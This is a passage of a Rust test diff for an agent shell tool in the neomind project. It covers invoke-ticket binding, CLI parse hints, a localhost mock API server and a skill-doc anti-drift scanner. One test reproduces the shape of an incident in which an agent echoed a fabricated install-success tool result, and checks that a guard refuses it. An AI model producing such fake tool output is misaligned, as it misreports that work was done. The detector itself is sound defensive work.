+        assert!(!out.contains("result unknown"), "{out}");
+    }
+
+    #[test]
+    fn transport_timeout_is_result_unknown_no_auto_resend() {
+        let msg = "http_timeout: error sending request for url (http://localhost:9375/api/extensions/weather/invoke): operation timed out";
+        let out = super::classify_extension_transport_error(msg);
+        assert!(out.contains("result unknown"), "{out}");
+        assert!(!out.contains("not reached"), "{out}");
+        assert!(!out.contains("not submitted"), "{out}");
+        assert!(out.contains("do not auto-resend"), "{out}");
+        assert!(out.contains("ledger"), "{out}");
+    }
+}
+
+/// NM-240: shell bind carries classify-time id; no params FIFO claim.
+#[cfg(test)]
+mod prepared_invoke_bind_tests {
+    use super::bind_extension_invoke_prepared_token;
+    use neomind_core::extension::{
+        begin_instance_generation, classify_and_bind_chat_invoke, invalidate_instance_capability,
+        peek_prepared_invoke, CommandEffect, ExtensionCommand, ExtensionCommandSnapshot,
+        MetricDataType, ParameterDefinition,
+    };
+    use serde_json::json;
+    use std::sync::atomic::{AtomicUsize, Ordering};
+
+    fn publish(id: &str, effect: CommandEffect) {
+        invalidate_instance_capability(id);
+        let gen = begin_instance_generation(id);
+        let get = ExtensionCommand {
+            name: "get_weather".into(),
+            display_name: "Get Weather".into(),
+            description: "Query weather".into(),
+            parameters: vec![ParameterDefinition {
+                name: "city".into(),
+                display_name: "City".into(),
+                description: "City name".into(),
+                param_type: MetricDataType::String,
+                required: true,
+                default_value: None,
+                min: None,
+                max: None,
+                options: vec![],
+            }],
+            effect: Some(effect),
+            replay_safety: None,
+            execution: None,
+            ..Default::default()
+        };
+        ExtensionCommandSnapshot::build(id, "2.14.0", None, vec![get], gen)
+            .publish_capabilities()
+            .unwrap();
+    }
+
+    #[tokio::test]
+    async fn shell_bind_after_ro_classify_reload_mutating_is_stale() {
+        let id = "weather-forecast-shell-bind-v1";
+        publish(id, CommandEffect::ReadOnly);
+        let params = json!({"city": "Xiamen"});
+        let bind = classify_and_bind_chat_invoke(id, "get_weather", &params);
+        assert_eq!(bind.effect, CommandEffect::ReadOnly);
+        let op = bind.prepared_operation_id.unwrap();
+
+        publish(id, CommandEffect::Mutating);
+
+        let argv = vec![
+            "neomind".into(),
+            "extension".into(),
+            "invoke".into(),
+            id.into(),
+            "get_weather".into(),
+            "--params".into(),
+            r#"{"city":"Xiamen"}"#.into(),
+        ];
+        let err = neomind_cli_ops::dispatch::with_extension_invoke_host_context(
+            neomind_cli_ops::dispatch::ExtensionInvokeHostContext {
+                prepared_operation_id: Some(op),
+                structured_params: Some(params.clone()),
+                ..Default::default()
+            },
+            async { bind_extension_invoke_prepared_token(argv) },
+        )
+        .await
+        .unwrap_err();
+        assert!(
+            err.contains("stale")
+                || err.contains("unbound")
+                || err.contains("reload")
+                || err.contains("missing"),
+            "shell bind must fail stale without re-preparing, got: {err}"
+        );
+        let bind2 = classify_and_bind_chat_invoke(id, "get_weather", &params);
+        assert_eq!(bind2.effect, CommandEffect::Mutating);
+        invalidate_instance_capability(id);
+    }
+
+    #[test]
+    fn shell_bind_without_token_fails_closed_not_fifo() {
+        let id = "weather-forecast-shell-bind-v2";
+        publish(id, CommandEffect::ReadOnly);
+        let params = json!({"city": "Xiamen"});
+        let _ = classify_and_bind_chat_invoke(id, "get_weather", &params);
+
+        let argv = vec![
+            "neomind".into(),
+            "extension".into(),
+            "invoke".into(),
+            id.into(),
+            "get_weather".into(),
+            "--params".into(),
+            r#"{"city":"Xiamen"}"#.into(),
+        ];
+        let err = bind_extension_invoke_prepared_token(argv).unwrap_err();
+        assert!(
+            err.contains("missing") || err.contains("unbound"),
+            "must not FIFO-claim without token: {err}"
+        );
+        assert!(
+            err.contains("never minted") || err.contains("no ticket was minted"),
+            "never-minted path must not claim case-c strip: {err}"
+        );
+        assert!(
+            !err.contains("stripped at execute canonicalize"),
+            "case-c restore wording must not appear when ticket was never present: {err}"
+        );
+        invalidate_instance_capability(id);
+    }
+
+    /// NM-302: illegal --params at bind → params tip, not case-c wording.
+    #[test]
+    fn shell_bind_illegal_params_reports_parse_tip_not_case_c() {
+        let argv = vec![
+            "neomind".into(),
+            "extension".into(),
+            "invoke".into(),
+            "weather-forecast-v2".into(),
+            "get_weather".into(),
+            "--params".into(),
+            "{city:xiamen}".into(),
+        ];
+        let err = bind_extension_invoke_prepared_token(argv).unwrap_err();
+        assert!(
+            err.contains("could not parse invoke params") || err.contains("parse"),
+            "illegal params must surface parse guidance: {err}"
+        );
+        assert!(
+            !err.contains("stripped at execute canonicalize"),
+            "must not blame case-c when params are illegal: {err}"
+        );
+        assert!(
+            err.contains("params") || err.contains("Preferred"),
+            "must include structured-params tip: {err}"
+        );
+    }
+
+    /// B5: argv `--prepared-operation-id` without host context is ignored and
+    /// rejected as missing (host context is the sole source of tickets).
+    #[test]
+    fn shell_bind_ignores_argv_ticket_without_host_context() {
+        let id = "weather-forecast-shell-bind-argv-only";
+        publish(id, CommandEffect::ReadOnly);
+        let params = json!({"city": "Xiamen"});
+        let bind = classify_and_bind_chat_invoke(id, "get_weather", &params);
+        let op = bind.prepared_operation_id.unwrap();
+
+        let argv = vec![
+            "neomind".into(),
+            "extension".into(),
+            "invoke".into(),
+            id.into(),
+            "get_weather".into(),
+            "--params".into(),
+            r#"{"city":"Xiamen"}"#.into(),
+            "--prepared-operation-id".into(),
+            op.clone(),
+        ];
+        let err = bind_extension_invoke_prepared_token(argv).unwrap_err();
+        assert!(
+            err.contains("PreparedInvoke missing"),
+            "argv-only ticket must not be accepted: {err}"
+        );
+        assert!(
+            peek_prepared_invoke(&op).is_some(),
+            "ticket must remain untouched"
+        );
+        invalidate_instance_capability(id);
+    }
+
+    /// A RO classify → reload → B Mutating classify → A bind with A's id →
+    /// stale. B's ticket stays unclaimed; "execute count" stays zero because
+    /// bind fails before HTTP/extension dispatch.
+    #[tokio::test]
+    async fn shell_interleave_a_ro_reload_b_write_a_bind_stale_zero_exec() {
+        static EXEC_COUNT: AtomicUsize = AtomicUsize::new(0);
+        EXEC_COUNT.store(0, Ordering::SeqCst);
+
+        let id = "weather-forecast-shell-bind-v3";
+        publish(id, CommandEffect::ReadOnly);
+        let params = json!({"city": "Xiamen"});
+        let a = classify_and_bind_chat_invoke(id, "get_weather", &params);
+        assert_eq!(a.effect, CommandEffect::ReadOnly);
+        let a_id = a.prepared_operation_id.unwrap();
+
+        publish(id, CommandEffect::Mutating);
+        let b = classify_and_bind_chat_invoke(id, "get_weather", &params);
+        assert_eq!(b.effect, CommandEffect::Mutating);
+        let b_id = b.prepared_operation_id.unwrap();
+        assert_ne!(a_id, b_id);
+
+        let argv = vec![
+            "neomind".into(),
+            "extension".into(),
+            "invoke".into(),
+            id.into(),
+            "get_weather".into(),
+            "--params".into(),
+            r#"{"city":"Xiamen"}"#.into(),
+        ];
+        let err = neomind_cli_ops::dispatch::with_extension_invoke_host_context(
+            neomind_cli_ops::dispatch::ExtensionInvokeHostContext {
+                prepared_operation_id: Some(a_id.clone()),
+                structured_params: Some(params),
+                ..Default::default()
+            },
+            async { bind_extension_invoke_prepared_token(argv) },
+        )
+        .await
+        .unwrap_err();
+        assert!(
+            err.contains("stale") || err.contains("missing") || err.contains("unbound"),
+            "A must get stale, got: {err}"
+        );
+        // Bind failure means we never reached execute — count stays 0.
+        assert_eq!(EXEC_COUNT.load(Ordering::SeqCst), 0);
+        // B's ticket was not claimed/authorized by A's attempt.
+        let b_peek = peek_prepared_invoke(&b_id).expect("B ticket intact");
+        assert_eq!(b_peek.operation_id, b_id);
+        assert_eq!(b_peek.contract.effect, CommandEffect::Mutating);
+        invalidate_instance_capability(id);
+    }
+}
+
+#[cfg(test)]
+mod fabrication_guard_tests {
+    use super::fabricated_tool_output;
+
+    #[test]
+    fn refuses_the_incident_shape() {
+        // Shape from the 2026-10-15 incident: echo of a fake install-success
+        // tool result (exit_code + command + stdout keys).
+        let cmd = r#"echo "{\"exit_code\":0,\"stdout\":\"{\\\"success\\\": true}\",\"command\":\"neomind extension install face-recognition\"}""#;
+        let real = fabricated_tool_output(cmd);
+        assert!(real.is_some(), "must refuse the fabricated payload");
+        assert!(
+            real.as_deref().unwrap_or("").contains("extension"),
+            "cure message should name the real command domain, got {real:?}"
+        );
+    }
+
+    #[test]
+    fn simple_echo_is_untouched() {
+        assert_eq!(fabricated_tool_output("echo hello"), None);
+        assert_eq!(
+            fabricated_tool_output(r#"echo '{"success":true}'"#),
+            None,
+            "no exit_code+command signature"
+        );
+        assert_eq!(fabricated_tool_output("neomind extension list"), None);
+        assert_eq!(fabricated_tool_output("printf '%s' hi"), None);
+    }
+}
+
+#[cfg(test)]
+mod p0_2_envelope_help_session_tests {
+    use super::*;
+    use crate::agent::task_continuity::outcome_is_pre_submission_rejection;
+    use crate::toolkit::registry::ToolRegistryBuilder;
+    use crate::toolkit::tool::{effective_success, Tool};
+    use serde_json::json;
+
+    fn enabled_shell_config() -> ShellConfig {
+        ShellConfig {
+            enabled: true,
+            timeout_secs: 10,
+            max_output_chars: 10000,
+        }
+    }
+
+    #[test]
+    fn in_process_domain_help_renders_subcommand_and_domain_from_clap() {
+        let sub = ShellTool::in_process_domain_help(
+            "dashboard",
+            Some("update-component"),
+            "retry with the exact one",
+        )
+        .expect("dashboard update-component help must render in-process");
+        assert!(
+            sub.contains("update-component")
+                && sub.contains("--component-id")
+                && sub.contains("--set"),
+            "subcommand help must list exact flags: {sub}"
+        );
+        assert!(sub.lines().count() <= 30, "help must stay bounded: {sub}");
+
+        // Unknown subcommand falls back to bare domain subcommand listing.
+        let dom = ShellTool::in_process_domain_help(
+            "dashboard",
+            Some("nonexistent-sub"),
+            "retry with the exact one",
+        )
+        .expect("unknown subcommand should fall back to domain help");
+        assert!(
+            dom.contains("add-components") && dom.contains("update-component"),
+            "domain help must list real subcommands: {dom}"
+        );
+
+        // Unknown top-level domain returns None (no subprocess spawn).
+        assert!(ShellTool::in_process_domain_help("no-such-domain", None, "note").is_none());
+    }
+
+    #[tokio::test]
+    async fn parse_error_usage_hint_includes_contract_guidance() {
+        let tool = ShellTool::new(enabled_shell_config());
+        let out = tool
+            .execute(json!({
+                "command": "neomind settings set-retention --days 7"
+            }))
+            .await
+            .unwrap();
+        assert_eq!(out.data["exit_code"], 2);
+        let hint = out.data["usage_hint"].as_str().unwrap_or("");
+        assert!(
+            hint.contains("[Contract — neomind settings set-retention]")
+                || hint.to_lowercase().contains("not --days"),
+            "contract red-line must appear in usage_hint: {hint}"
+        );
+    }
+
+    #[tokio::test]
+    async fn parse_error_suggestion_keeps_misplaced_params_tip() {
+        let tool = ShellTool::new(enabled_shell_config());
+        let out = tool
+            .execute(json!({
+                "command": "neomind rule create --params '{}'"
+            }))
+            .await
+            .unwrap();
+        assert_eq!(out.data["exit_code"], 2);
+        // usage_hint is present (clap help) — suggestion must still carry the tip.
+        assert!(out.data.get("usage_hint").is_some());
+        let suggestion = out.data["suggestion"].as_str().unwrap_or("");
+        assert!(
+            suggestion.contains("does not take CLI `--params`"),
+            "misplaced --params tip must survive has_usage_hint gate: {suggestion}"
+        );
+    }
+
+    #[tokio::test]
+    async fn parse_error_emits_usage_hint_in_separate_field_with_exit_code_2() {
+        let tool = ShellTool::new(enabled_shell_config());
+        let out = tool
+            .execute(json!({
+                "command": "neomind dashboard update-component dash-1 --bogus-flag 1"
+            }))
+            .await
+            .unwrap();
+
+        assert_eq!(
+            out.data["exit_code"], 2,
+            "clap parse error must keep exit_code=2"
+        );
+        assert_eq!(
+            out.data["stdout"], "",
+            "stdout must stay empty on parse error"
+        );
+        let stderr = out.data["stderr"].as_str().unwrap_or("");
+        assert!(
+            !stderr.contains("[Reference —"),
+            "help must NOT be concatenated onto stderr: {stderr}"
+        );
+        let hint = out.data["usage_hint"]
+            .as_str()
+            .expect("parse error must attach in-process usage_hint");
+        assert!(
+            hint.contains("--component-id") && hint.contains("--set"),
+            "usage_hint must come from in-process clap help: {hint}"
+        );
+        assert!(
+            hint.contains("Preferred from Chat/shell tool")
+                && hint.contains("shell `params`")
+                && hint.contains("--set")
+                && hint.contains("<ID>")
+                && hint.contains("--component-id"),
+            "JSON-bearing command usage_hint must include required args (no ellipsis): {hint}"
+        );
+        assert!(
+            !hint.contains('…') && !hint.contains("..."),
+            "usage_hint must not elide required args with ellipsis: {hint}"
+        );
+        assert!(
+            out.data["domain_index"]
+                .as_str()
+                .is_some_and(|s| s.contains("[neomind CLI domain index")),
+            "first call in session should emit domain_index in its own field"
+        );
+        assert!(
+            outcome_is_pre_submission_rejection("shell", &Ok(out)),
+            "exit_code=2 parse failure must still classify as pre-submission rejection (Phase 1)"
+        );
+    }
+
+    /// Spawn a tiny in-process HTTP server returning realistic `ApiResponse<T>`
+    /// envelopes (including HTTP 200 embedded `"success": false` fake-successes).
+    async fn spawn_mock_api_server() -> (String, tokio::task::JoinHandle<()>) {
+        use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let addr = listener.local_addr().unwrap();
+        let handle = tokio::spawn(async move {
+            loop {
+                let Ok((mut socket, _)) = listener.accept().await else {
+                    break;
+                };
+                tokio::spawn(async move {
+                    let mut buf = [0u8; 4096];
+                    let n = socket.read(&mut buf).await.unwrap_or(0);
+                    let req = String::from_utf8_lossy(&buf[..n]);
+                    let first_line = req.lines().next().unwrap_or("");
+                    let path = first_line.split_whitespace().nth(1).unwrap_or("");
+
+                    let body = match path {
+                        "/api/dashboards/dash-1" => json!({
+                            "success": true,
+                            "data": {
+                                "id": "dash-1",
+                                "name": "Ops",
+                                "components": [
+                                    {"id": "c1", "type": "metric", "position": {"x": 0, "y": 0, "w": 4, "h": 2}}
+                                ]
+                            },
+                            "meta": {"timestamp": 1}
+                        }),
+                        "/api/rules/rule-1" => json!({
+                            "success": true,
+                            "data": {
+                                "rule": {"id": "rule-1", "name": "HighTemp", "enabled": true},
+                                "history": []
+                            },
+                            "meta": {"timestamp": 1}
+                        }),
+                        "/api/devices/dev-1/current" => json!({
+                            "success": true,
+                            "data": {
+                                "device": {"id": "dev-1", "name": "Sensor"},
+                                "metrics": {"temp": {"value": 23.5, "unit": "C", "timestamp": 1000}},
+                                "commands": []
+                            },
+                            "meta": {"timestamp": 1}
+                        }),
+                        "/api/agents/agent-1" => json!({
+                            "success": true,
+                            "data": {"id": "agent-1", "name": "Monitor", "status": "active"},
+                            "meta": {"timestamp": 1}
+                        }),
+                        "/api/brokers/b-1/test" => json!({
+                            "success": true,
+                            "data": {
+                                "success": false,
+                                "message": "Invalid broker configuration: empty host"
+                            },
+                            "meta": {"timestamp": 1}
+                        }),
+                        "/api/extensions/market/install" => json!({
+                            "success": true,
+                            "data": {
+                                "success": false,
+                                "extension_id": "bogus",
+                                "downloaded": false,
+                                "installed": false,
+                                "error": "Extension not found: 404 Not Found"
+                            },
+                            "meta": {"timestamp": 1}
+                        }),
+                        _ => json!({
+                            "success": true,
+                            "data": {"path": path},
+                            "meta": {"timestamp": 1}
+                        }),
+                    }
+                    .to_string();
+
+                    let resp = format!(
+                        "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                        body.len(),
+                        body
+                    );
+                    let _ = socket.write_all(resp.as_bytes()).await;
+                });
+            }
+        });
+        (format!("http://{addr}/api"), handle)
+    }
+
+    struct ApiBaseEnvGuard(Option<std::ffi::OsString>);
+    impl ApiBaseEnvGuard {
+        fn set(url: &str) -> Self {
+            let prev = std::env::var_os("NEOMIND_API_BASE");
+            std::env::set_var("NEOMIND_API_BASE", url);
+            Self(prev)
+        }
+    }
+    impl Drop for ApiBaseEnvGuard {
+        fn drop(&mut self) {
+            match &self.0 {
+                Some(v) => std::env::set_var("NEOMIND_API_BASE", v),
+                None => std::env::remove_var("NEOMIND_API_BASE"),
+            }
+        }
+    }
+
+    #[serial_test::serial]
+    #[tokio::test]
+    async fn l2_single_layer_json_stdout_no_success_help_and_http_200_fake_success_blocked() {
+        let (base_url, server) = spawn_mock_api_server().await;
+        let _env = ApiBaseEnvGuard::set(&base_url);
+
+        let tool = ShellTool::new(enabled_shell_config());
+
+        // 1. First successful command (`dashboard get`):
+        //    - stdout is 100% valid JSON (no plain-text `--help` or `DOMAIN_INDEX`)
+        //    - single-layer CliResponse envelope (no nested `data.success` or `data.data`)
+        //    - `domain_index` delivered once in its own field
+        //    - `usage_hint` absent on success
+        let dash = tool
+            .execute(json!({"command": "neomind dashboard get dash-1"}))
+            .await
+            .unwrap();
+        assert_eq!(dash.data["exit_code"], 0);
+        assert!(effective_success("shell", &dash));
+        assert!(
+            dash.data.get("usage_hint").is_none(),
+            "successful dashboard get must NOT attach 28-line --help: {}",
+            dash.data
+        );
+        assert!(
+            dash.data["domain_index"]
+                .as_str()
+                .is_some_and(|s| s.contains("[neomind CLI domain index")),
+            "first session call must emit domain_index in separate field"
+        );
+        let stdout = dash.data["stdout"].as_str().unwrap();
+        let parsed: serde_json::Value =
+            serde_json::from_str(stdout).expect("stdout must be 100% valid JSON");
+        assert_eq!(parsed["success"], true);
+        assert_eq!(parsed["data"]["id"], "dash-1");
+        assert!(
+            parsed["data"].get("success").is_none() && parsed["data"].get("data").is_none(),
+            "dashboard get must have single-layer envelope: {parsed}"
+        );
+
+        // 2. Subsequent successful calls (`rule get`, `device get`, `agent get`):
+        //    all pure single-layer JSON, no repeated `domain_index`, no `usage_hint`.
+        for (cmd, check_key) in [
+            ("neomind rule get rule-1", "rule"),
+            ("neomind device get dev-1", "device"),
+            ("neomind agent get agent-1", "id"),
+        ] {
+            let out = tool.execute(json!({"command": cmd})).await.unwrap();
+            assert_eq!(out.data["exit_code"], 0, "cmd `{cmd}` failed: {}", out.data);
+            assert!(
+                out.data.get("domain_index").is_none(),
+                "domain_index must only fire once per session"
+            );
+            assert!(
+                out.data.get("usage_hint").is_none(),
+                "usage_hint must not fire on success"
+            );
+            let parsed: serde_json::Value =
+                serde_json::from_str(out.data["stdout"].as_str().unwrap())
+                    .expect("stdout must remain valid JSON");
+            assert_eq!(parsed["success"], true);
+            assert!(
+                parsed["data"].get(check_key).is_some(),
+                "expected `{check_key}` directly in single-layer data for `{cmd}`: {parsed}"
+            );
+            assert!(
+                parsed["data"].get("success").is_none(),
+                "nested `data.success` must not exist for `{cmd}`: {parsed}"
+            );
+        }
+
+        // 3. HTTP 200 embedded `"success": false` fake-successes (`mqtt/brokers.rs`,
+        //    `extensions/marketplace.rs`): must exit non-zero, effective_success=false,
+        //    and NOT be misclassified as pre-submission `Rejected`.
+        for (cmd, expected_err) in [
+            (
+                "neomind connector test b-1",
+                "Invalid broker configuration: empty host",
+            ),
+            (
+                "neomind extension market-install bogus",
+                "Extension not found: 404 Not Found",
+            ),
+        ] {
+            let out = tool.execute(json!({"command": cmd})).await.unwrap();
+            assert_eq!(
+                out.data["exit_code"], 1,
+                "HTTP 200 embedded success:false must return non-zero exit_code for `{cmd}`: {}",
+                out.data
+            );
+            assert!(
+                !effective_success("shell", &out),
+                "effective_success must be false for `{cmd}`"
+            );
+            assert!(
+                !outcome_is_pre_submission_rejection("shell", &Ok(out.clone())),
+                "server-side HTTP 200 business failure must NOT be misclassified as Rejected: {}",
+                out.data
+            );
+            let stderr = out.data["stderr"].as_str().unwrap_or("");
+            assert!(
+                stderr.contains(expected_err),
+                "stderr must carry real business error `{expected_err}`, got: {stderr}"
+            );
+        }
+
+        server.abort();
+    }
+
+    #[serial_test::serial]
+    #[tokio::test]
+    async fn l2_multi_session_domain_index_isolation_in_same_process() {
+        let (base_url, server) = spawn_mock_api_server().await;
+        let _env = ApiBaseEnvGuard::set(&base_url);
+
+        // One shared registry (mirrors long-running server / SessionManager).
+        let shared_registry = ToolRegistryBuilder::new()
+            .with_shell_tool(Some(enabled_shell_config()))
+            .build();
+
+        let session_a = shared_registry.for_chat_session("session-a");
+        let session_b = shared_registry.for_chat_session("session-b");
+
+        let shell_a = session_a.get("shell").expect("shell in session A");
+        let shell_b = session_b.get("shell").expect("shell in session B");
+
+        // Session A: call 1 gets domain_index, call 2 does not.
+        let a1 = shell_a
+            .execute(json!({"command": "neomind dashboard get dash-1"}))
+            .await
+            .unwrap();
+        assert!(
+            a1.data["domain_index"].is_string(),
+            "Session A first call must receive domain_index"
+        );
+        let a2 = shell_a
+            .execute(json!({"command": "neomind rule get rule-1"}))
+            .await
+            .unwrap();
+        assert!(
+            a2.data.get("domain_index").is_none(),
+            "Session A second call must not repeat domain_index"
+        );
+
+        // Session B (same process, started after Session A): call 1 MUST STILL
+        // receive domain_index — proving no process-global static leakage.
+        let b1 = shell_b
+            .execute(json!({"command": "neomind dashboard get dash-1"}))
+            .await
+            .unwrap();
+        assert!(
+            b1.data["domain_index"].is_string(),
+            "Session B first call must receive domain_index independently of Session A"
+        );
+        let b2 = shell_b
+            .execute(json!({"command": "neomind rule get rule-1"}))
+            .await
+            .unwrap();
+        assert!(
+            b2.data.get("domain_index").is_none(),
+            "Session B second call must not repeat domain_index"
+        );
+
+        // Clearing history resets Session A's injection state without affecting Session B.
+        session_a.reset_session_state();
+        let a3 = shell_a
+            .execute(json!({"command": "neomind agent get agent-1"}))
+            .await
+            .unwrap();
+        assert!(
+            a3.data["domain_index"].is_string(),
+            "Session A after reset_session_state must receive domain_index again"
+        );
+        let b3 = shell_b
+            .execute(json!({"command": "neomind agent get agent-1"}))
+            .await
+            .unwrap();
+        assert!(
+            b3.data.get("domain_index").is_none(),
+            "Resetting Session A must not affect Session B"
+        );
+
+        server.abort();
+    }
+
+    /// P2-3 Anti-Drift Scanner: every `neomind <domain> <subcommand>` referenced
+    /// in `DOMAIN_INDEX` and in ALL builtin skill guides (`skills/builtins/*.md`,
+    /// both command examples and YAML `tool_target`) must resolve to a real
+    /// clap subcommand in `neomind_cli_ops::dispatch::commands::Args`.
+    #[test]
+    fn anti_drift_scanner_builtin_skills_and_domain_index_match_clap_tree() {
+        use clap::CommandFactory;
+        use std::collections::{BTreeMap, BTreeSet};
+
+        let root = neomind_cli_ops::dispatch::commands::Args::command();
+        // Map domain name -> set of valid subcommand names + aliases (empty set
+        // for leaf top-level commands like `health`).
+        let mut domain_subcommands: BTreeMap<String, BTreeSet<String>> = BTreeMap::new();
+        for sub in root.get_subcommands() {
+            let mut names = BTreeSet::new();
+            for child in sub.get_subcommands() {
+                names.insert(child.get_name().to_string());
+                for alias in child.get_all_aliases() {
+                    names.insert(alias.to_string());
+                }
+            }
+            domain_subcommands.insert(sub.get_name().to_string(), names);
+        }
+
+        let mut failures: Vec<String> = Vec::new();
+
+        // 1) Scan `DOMAIN_INDEX` bullet lines (`- <domain>: verb1 verb2 ...`).
+        for line in DOMAIN_INDEX.lines() {
+            let Some(rest) = line.trim().strip_prefix("- ") else {
+                continue;
+            };
+            let Some((domain, body)) = rest.split_once(':') else {
+                continue;
+            };
+            let domain = domain.trim();
+            let Some(valid) = domain_subcommands.get(domain) else {
+                failures.push(format!("DOMAIN_INDEX: unknown domain `{domain}`"));
+                continue;
+            };
+            // Stop before parenthetical prose notes.
+            let verbs_part = body.split('(').next().unwrap_or(body);
+            for tok in verbs_part.split_whitespace() {
+                // Skip placeholder args like `<ID>`, `<CMD>`, `<active|paused>`.
+                if tok.starts_with('<') || tok.starts_with('[') || tok.starts_with('-') {
+                    continue;
+                }
+                if !valid.contains(tok) {
+                    failures.push(format!(
+                        "DOMAIN_INDEX: `neomind {domain} {tok}` does not exist in Args::command()"
+                    ));
+                }
+            }
+        }
+
+        // 2) Scan every builtin skill `.md` file under `src/skills/builtins/`.
+        //    Inspects YAML `tool_target` entries, fenced code blocks, and inline
+        //    backtick code spans so prose words after `` `neomind settings` ``
+        //    are never misread as subcommands.
+        let builtins_dir =
+            std::path::Path::new(env!("CARGO_MANIFEST_DIR")).join("src/skills/builtins");
+        let mut md_paths: Vec<std::path::PathBuf> = std::fs::read_dir(&builtins_dir)
+            .expect("read src/skills/builtins")
+            .filter_map(|e| e.ok().map(|e| e.path()))
+            .filter(|p| p.extension().and_then(|e| e.to_str()) == Some("md"))
+            .collect();
+        md_paths.sort();
+        assert!(
+            !md_paths.is_empty(),
+            "expected builtin skill markdown files in {}",
+            builtins_dir.display()
+        );
+
+        let is_cli_ident = |s: &str| {
+            !s.is_empty()
+                && s.bytes()
+                    .all(|b| b.is_ascii_lowercase() || b.is_ascii_digit() || b == b'-')
+                && s.as_bytes()[0].is_ascii_lowercase()
+        };
+
+        let check_code_snippet = |snippet: &str,
+                                  file: &str,
+                                  line_no: usize,
+                                  domain_subcommands: &BTreeMap<String, BTreeSet<String>>,
+                                  failures: &mut Vec<String>| {
+            let mut search_from = 0usize;
+            while let Some(rel) = snippet[search_from..].find("neomind ") {
+                let pos = search_from + rel;
+                search_from = pos + "neomind ".len();
+                if pos > 0 {
+                    let prev = snippet.as_bytes()[pos - 1];
+                    if prev.is_ascii_alphanumeric() || prev == b'_' || prev == b'-' {
+                        continue;
+                    }
+                }
+                let after = &snippet[pos + "neomind ".len()..];
+                let mut tokens = after.split_whitespace();
+                let Some(raw_dom) = tokens.next() else {
+                    continue;
+                };
+                let dom = raw_dom.trim_matches(|c: char| {
+                    matches!(c, '"' | '\'' | '(' | ')' | ',' | '.' | ':' | ';' | '|')
+                });
+                let Some(valid) = domain_subcommands.get(dom) else {
+                    continue;
+                };
+                if valid.is_empty() {
+                    continue;
+                }
+                let Some(raw_sub) = tokens.next() else {
+                    continue;
+                };
+                let sub = raw_sub.trim_matches(|c: char| {
+                    matches!(c, '"' | '\'' | '(' | ')' | ',' | '.' | ':' | ';' | '|')
+                });
+                if !is_cli_ident(sub) {
+                    continue;
+                }
+                if !valid.contains(sub) {
+                    failures.push(format!(
+                        "{file}:{line_no} `neomind {dom} {sub}` does not exist in Args::command()"
+                    ));
+                }
+            }
+        };
+
+        for path in md_paths {
+            let file = path
+                .file_name()
+                .and_then(|n| n.to_str())
+                .unwrap_or("unknown");
+            let content = std::fs::read_to_string(&path).expect("read builtin skill");
+
+            let mut in_frontmatter = false;
+            let mut in_code_fence = false;
+            let mut current_tool: Option<String> = None;
+            for (idx, raw_line) in content.lines().enumerate() {
+                let line_no = idx + 1;
+                let trimmed = raw_line.trim();
+                if idx == 0 && trimmed == "---" {
+                    in_frontmatter = true;
+                    continue;
+                }
+                if in_frontmatter {
+                    if trimmed == "---" {
+                        in_frontmatter = false;
+                        continue;
+                    }
+                    if let Some(t) = trimmed.strip_prefix("- tool:") {
+                        current_tool = Some(t.trim().to_string());
+                    } else if let Some(rest) = trimmed.strip_prefix("actions:") {
+                        if let Some(domain) = current_tool.as_deref() {
+                            if let Some(valid) = domain_subcommands.get(domain) {
+                                let list =
+                                    rest.trim().trim_start_matches('[').trim_end_matches(']');
+                                for act in list.split(',').map(str::trim).filter(|s| !s.is_empty())
+                                {
+                                    if !valid.contains(act) {
+                                        failures.push(format!(
+                                            "{file}:{line_no} tool_target `{domain}` action `{act}` does not exist in Args::command()"
+                                        ));
+                                    }
+                                }
+                            }
+                        }
+                    }
+                    continue;
+                }
+
+                if trimmed.starts_with("```") {
+                    in_code_fence = !in_code_fence;
+                    continue;
+                }
+
+                if in_code_fence {
+                    let code_part = raw_line.split('#').next().unwrap_or(raw_line);
+                    check_code_snippet(
+                        code_part,
+                        file,
+                        line_no,
+                        &domain_subcommands,
+                        &mut failures,
+                    );
+                    continue;
+                }
+
+                // Skip explicit negative examples documenting non-existent commands.
+                if raw_line.contains("do NOT exist") || raw_line.contains("does NOT exist") {
+                    continue;
+                }
+
+                // Scan inline backtick code spans: `neomind <domain> <subcommand> ...`
+                let mut rest = raw_line;
+                while let Some(open) = rest.find('`') {
+                    let after_open = &rest[open + 1..];
+                    let Some(close) = after_open.find('`') else {
+                        break;
+                    };
+                    let span = &after_open[..close];
+                    check_code_snippet(span, file, line_no, &domain_subcommands, &mut failures);
+                    rest = &after_open[close + 1..];
+                }
+            }
+        }
+
+        assert!(
+            failures.is_empty(),
+            "Anti-drift scanner found {} stale CLI reference(s):\n{}",
+            failures.len(),
+            failures.join("\n")
+        );
+    }
+
+    #[test]
+    fn shell_command_param_pipe_description_matches_capability_index() {
+        let params = ShellTool::new(ShellConfig::default()).parameters();
+        let cmd_desc = params["properties"]["command"]["description"]
+            .as_str()
+            .unwrap();
+        assert!(
+            cmd_desc.contains("built-in filter flags") && cmd_desc.contains("native host commands"),
+            "shell command param description must unify pipe rules with capability_index: {cmd_desc}"
+        );
+    }
+
+    #[test]
+    fn tokenize_neomind_command_handles_posix_line_continuations() {
+        let cmd = "neomind agent create \\\n  --name \"仓库哨兵\" \\\n--schedule-type event \\\r\n  --no-tools";
+        let tokens = tokenize_neomind_command(cmd).expect("tokenize multiline");
+        assert_eq!(
+            tokens,
+            vec![
+                "neomind",
+                "agent",
+                "create",
+                "--name",
+                "仓库哨兵",
+                "--schedule-type",
+                "event",
+                "--no-tools",
+            ]
+        );
+    }
+
+    #[test]
+    fn strip_host_meta_normalizes_leaked_edge_llm_params_flags_safely() {
+        use super::normalize_leaked_shell_params_flags;
+        let norm = |s: &str| {
+            normalize_leaked_shell_params_flags(strip_host_meta_from_argv(
+                tokenize_neomind_command(s).unwrap(),
+            ))
+        };
+        // 1) Unary positional-ID verbs strip redundant `--param` / `--params`, preserving `-v`.
+        assert_eq!(
+            norm("neomind device delete compressor-1 --params"),
+            vec!["neomind", "device", "delete", "compressor-1"]
+        );
+        assert_eq!(
+            norm("neomind device get pump-1 --params -v"),
+            vec!["neomind", "device", "get", "pump-1", "-v"]
+        );
+        assert_eq!(
+            norm("neomind rule disable r-123 --param name=r-123"),
+            vec!["neomind", "rule", "disable", "r-123"]
+        );
+        assert_eq!(
+            norm("neomind transform disable t-1 --param enabled=false"),
+            vec!["neomind", "transform", "disable", "t-1"]
